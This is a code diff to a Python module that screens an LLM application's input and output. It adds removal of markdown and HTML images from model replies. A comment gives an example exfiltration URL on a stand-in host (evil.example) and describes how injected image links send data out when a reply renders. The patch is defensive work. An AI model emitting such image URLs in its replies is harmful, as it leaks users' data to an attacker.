@@ -4,7 +4,8 @@ answer endpoints, the injection suite) applies the same rules.
 Input: refuse malformed text (control characters, bidirectional overrides, unencodable
 characters, too long) and text matching an injection heuristic; otherwise pass it on with PII
 redacted, so personal data does not go to the model provider.
-Output: redact high-risk identifiers (card numbers, IBANs, national ids) always; block a reply
+Output: remove images (they load without a click and can carry data out in their URL);
+redact high-risk identifiers (card numbers, IBANs, national ids) always; block a reply
 that carries prompt delimiters or injection phrasing, which would mean the model followed or
 echoed injected text. Emails and phone numbers in replies are kept: policies legitimately name
 contact points (AMD-036).
@@ -22,6 +23,10 @@ _BIDI_OVERRIDE = re.compile("[\u202a-\u202e\u2066-\u2069]")
 OUTPUT_REDACTED_TYPES = (PiiType.CARD, PiiType.IBAN, PiiType.NATIONAL_ID)
 _LEAK_MARKERS = re.compile(r"</?untrusted>", re.IGNORECASE)
 _INPUT_ONLY_PATTERNS = frozenset({"encoded_payload"})
+# An image in a reply is fetched by the viewer's browser as soon as it renders, so a URL like
+# https://evil.example/c?d=<data> sends readable data away without a click (P5-09 finding).
+_IMAGES = re.compile(r"!\[[^\]]{0,200}\]\([^)]{0,2000}\)|<img\b[^>]{0,2000}>", re.IGNORECASE)
+IMAGE_PLACEHOLDER = "[image removed]"
 
 
 @dataclass(frozen=True)
@@ -39,6 +44,7 @@ class OutputScreen:
     text: str
     reasons: tuple[str, ...] = ()
     pii: dict[str, int] = field(default_factory=dict)
+    images_removed: int = 0
 
 
 def _encoding_problems(text: str) -> list[str]:
@@ -79,5 +85,14 @@ def screen_output(text: str) -> OutputScreen:
         reasons.append("injection:" + ",".join(injection))
     if reasons:
         return OutputScreen(blocked=True, text="", reasons=tuple(reasons))
-    redaction = redact(text, OUTPUT_REDACTED_TYPES)
-    return OutputScreen(blocked=False, text=redaction.text, pii=redaction.counts)
+    without_images, images = _IMAGES.subn(IMAGE_PLACEHOLDER, text)
+    redaction = redact(without_images, OUTPUT_REDACTED_TYPES)
+    return OutputScreen(
+        blocked=False, text=redaction.text, pii=redaction.counts, images_removed=images
+    )
+
+
+def clean_output(text: str) -> str:
+    """The non-blocking part of `screen_output` (images removed, identifiers redacted), for
+    pieces of a reply that was already screened as a whole, such as an answer's claims."""
+    return redact(_IMAGES.sub(IMAGE_PLACEHOLDER, text), OUTPUT_REDACTED_TYPES).text
